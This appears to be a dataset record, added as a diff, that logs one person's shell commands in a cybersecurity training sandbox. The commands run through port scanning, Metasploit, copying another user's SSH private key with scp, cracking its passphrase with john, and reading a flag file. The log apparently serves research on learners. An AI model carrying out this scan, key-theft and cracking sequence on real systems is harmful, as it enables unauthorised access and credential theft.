@@ -1,0 +1,587 @@
+{
+ "session_id": "svabensky-Locust_3302_2022-02-24_sandbox-93-0",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1645711836.212,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "nmap 1-1000 172.18.1.5",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "nmap -p- 172.18.1.5",
+   "t_start": 28.86400008201599,
+   "t_enter": 28.86400008201599,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "telnet 172.18.1.5 10000",
+   "t_start": 163.0329999923706,
+   "t_enter": 163.0329999923706,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "curl 172.18.1.5:10000",
+   "t_start": 309.8200001716614,
+   "t_enter": 309.8200001716614,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "curl 172.18.1.5:10000/unauthenticated/css/fonts-roboto.min.css?19369999999999902",
+   "t_start": 552.430999994278,
+   "t_enter": 552.430999994278,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "curl 172.18.1.5:10000/session_login.cgi",
+   "t_start": 625.433000087738,
+   "t_enter": 625.433000087738,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 6,
+   "text": "nmap -p- 172.18.1.5",
+   "t_start": 756.6130001544952,
+   "t_enter": 756.6130001544952,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 7,
+   "text": "curl 172.18.1.5:10000/sdfsdfsdf",
+   "t_start": 861.0810000896454,
+   "t_enter": 861.0810000896454,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 8,
+   "text": "curl -c - 172.18.1.5:10000/sdfsdfsdf",
+   "t_start": 896.433000087738,
+   "t_enter": 896.433000087738,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 9,
+   "text": "nmap 172.18.1.5",
+   "t_start": 981.6460001468658,
+   "t_enter": 981.6460001468658,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 10,
+   "text": "nmap -sV 172.18.1.5",
+   "t_start": 988.2420001029968,
+   "t_enter": 988.2420001029968,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 11,
+   "text": "nmap -sV -O 172.18.1.5",
+   "t_start": 996.268000125885,
+   "t_enter": 996.268000125885,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 12,
+   "text": "nmap -sn 172.18.1.5",
+   "t_start": 1027.0730001926422,
+   "t_enter": 1027.0730001926422,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 13,
+   "text": "nmap -sN 172.18.1.5",
+   "t_start": 1066.869000196457,
+   "t_enter": 1066.869000196457,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 14,
+   "text": "sudo nmap -sN 172.18.1.5",
+   "t_start": 1071.5590000152588,
+   "t_enter": 1071.5590000152588,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 15,
+   "text": "nmap -sV 172.18.1.5",
+   "t_start": 1143.3160002231598,
+   "t_enter": 1143.3160002231598,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 16,
+   "text": "msf",
+   "t_start": 1480.047000169754,
+   "t_enter": 1480.047000169754,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 17,
+   "text": "msfconsole",
+   "t_start": 1505.5910000801086,
+   "t_enter": 1505.5910000801086,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 18,
+   "text": "ifconig -a",
+   "t_start": 1948.6360001564026,
+   "t_enter": 1948.6360001564026,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 19,
+   "text": "ip a",
+   "t_start": 1967.726000070572,
+   "t_enter": 1967.726000070572,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 20,
+   "text": "msfconsole",
+   "t_start": 1984.228000164032,
+   "t_enter": 1984.228000164032,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 21,
+   "text": "msfconsole",
+   "t_start": 2839.2720000743866,
+   "t_enter": 2839.2720000743866,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 22,
+   "text": "ls ~",
+   "t_start": 4548.863000154495,
+   "t_enter": 4548.863000154495,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 23,
+   "text": "ls -la ~",
+   "t_start": 4552.929000139236,
+   "t_enter": 4552.929000139236,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 24,
+   "text": "ls ~/.ssh",
+   "t_start": 4569.029000043869,
+   "t_enter": 4569.029000043869,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 25,
+   "text": "ssh-keygen -t rsa -b 4096 -C \"quack@email.com\"",
+   "t_start": 4625.090000152588,
+   "t_enter": 4625.090000152588,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 26,
+   "text": "cat ~/.ssh/id_rsa.pub",
+   "t_start": 4648.793000221252,
+   "t_enter": 4648.793000221252,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 27,
+   "text": "msfconsole",
+   "t_start": 4720.9400000572205,
+   "t_enter": 4720.9400000572205,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 28,
+   "text": "ls ~/.ssh",
+   "t_start": 5074.723000049591,
+   "t_enter": 5074.723000049591,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 29,
+   "text": "cat ~/.ssh/authorized_keys",
+   "t_start": 5080.837000131607,
+   "t_enter": 5080.837000131607,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 30,
+   "text": "msfconsole",
+   "t_start": 5094.97400021553,
+   "t_enter": 5094.97400021553,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 31,
+   "text": "msfconsole",
+   "t_start": 5175.020000219345,
+   "t_enter": 5175.020000219345,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 32,
+   "text": "ssh eve@172.18.1.5",
+   "t_start": 5230.586000204086,
+   "t_enter": 5230.586000204086,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 33,
+   "text": "ls ~/.ssh/",
+   "t_start": 5252.1230001449585,
+   "t_enter": 5252.1230001449585,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 34,
+   "text": "exit",
+   "t_start": 5257.930000066757,
+   "t_enter": 5257.930000066757,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 35,
+   "text": "ls",
+   "t_start": 5259.193000078201,
+   "t_enter": 5259.193000078201,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 36,
+   "text": "cd ~",
+   "t_start": 5261.434000015259,
+   "t_enter": 5261.434000015259,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 37,
+   "text": "ls",
+   "t_start": 5262.759999990463,
+   "t_enter": 5262.759999990463,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 38,
+   "text": "scp eve@172.18.1.5/home/eve/.ssh ~/eve",
+   "t_start": 5331.007000207901,
+   "t_enter": 5331.007000207901,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 39,
+   "text": "scp eve@172.18.1.5/home/eve/.ssh/id_rsa ~/eve",
+   "t_start": 5343.120000123978,
+   "t_enter": 5343.120000123978,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 40,
+   "text": "scp eve@172.18.1.5/home/eve/.ssh/id_rsa ~/id_rsa",
+   "t_start": 5374.512000083923,
+   "t_enter": 5374.512000083923,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 41,
+   "text": "scp eve@172.18.1.5/home/eve/.ssh/id_rsa",
+   "t_start": 5401.071000099182,
+   "t_enter": 5401.071000099182,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 42,
+   "text": "scp eve@172.18.1.5/home/eve/.ssh/id_rsa here",
+   "t_start": 5407.226999998093,
+   "t_enter": 5407.226999998093,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 43,
+   "text": "scp eve@172.18.1.5 /home/eve/.ssh/id_rsa here",
+   "t_start": 5447.889000177383,
+   "t_enter": 5447.889000177383,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 44,
+   "text": "scp eve@172.18.1.5:/home/eve/.ssh/id_rsa here",
+   "t_start": 5460.025000095367,
+   "t_enter": 5460.025000095367,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 45,
+   "text": "scp eve@172.18.1.5:/home/eve/.ssh/id_rsa",
+   "t_start": 5465.258000135422,
+   "t_enter": 5465.258000135422,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 46,
+   "text": "ls",
+   "t_start": 5467.075000047684,
+   "t_enter": 5467.075000047684,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 47,
+   "text": "scp eve@172.18.1.5:/home/eve/.ssh/id_rsa id_rsa",
+   "t_start": 5472.543000221252,
+   "t_enter": 5472.543000221252,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 48,
+   "text": "scp eve@172.18.1.5:/home/eve/.ssh/id_rsa.pub id_rsa.pub",
+   "t_start": 5479.058000087738,
+   "t_enter": 5479.058000087738,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 49,
+   "text": "ls /usr/share/wordlists/",
+   "t_start": 5499.744000196457,
+   "t_enter": 5499.744000196457,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 50,
+   "text": "john",
+   "t_start": 5547.139000177383,
+   "t_enter": 5547.139000177383,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 51,
+   "text": "python ssh2john.py id_rsa > id_rsa.hash",
+   "t_start": 5652.920000076294,
+   "t_enter": 5652.920000076294,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 52,
+   "text": "ls",
+   "t_start": 5655.505000114441,
+   "t_enter": 5655.505000114441,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 53,
+   "text": "ls -la",
+   "t_start": 5659.090000152588,
+   "t_enter": 5659.090000152588,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 54,
+   "text": "ls -la .john/",
+   "t_start": 5665.188000202179,
+   "t_enter": 5665.188000202179,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 55,
+   "text": "python /usr/share/john/ssh2john.py id_rsa > id_rsa.hash",
+   "t_start": 5696.881000041962,
+   "t_enter": 5696.881000041962,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 56,
+   "text": "ls",
+   "t_start": 5698.68700003624,
+   "t_enter": 5698.68700003624,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 57,
+   "text": "john --wordlist=/usr/share/wordlists/rockyou.txt id_rsa.hash",
+   "t_start": 5726.780000209808,
+   "t_enter": 5726.780000209808,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 58,
+   "text": "ssh -i id_rsa eve@10.1.17.4",
+   "t_start": 5809.2880001068115,
+   "t_enter": 5809.2880001068115,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 59,
+   "text": "ls -la",
+   "t_start": 5879.266000032425,
+   "t_enter": 5879.266000032425,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 60,
+   "text": "ls -la top-secret/",
+   "t_start": 5883.695000171661,
+   "t_enter": 5883.695000171661,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 61,
+   "text": "cat top-secret/flag.txt",
+   "t_start": 5891.028000116348,
+   "t_enter": 5891.028000116348,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 62,
+   "text": "exit",
+   "t_start": 6082.675000190735,
+   "t_enter": 6082.675000190735,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 63,
+   "text": "exit",
+   "t_start": 6083.738000154495,
+   "t_enter": 6083.738000154495,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "human"
+}
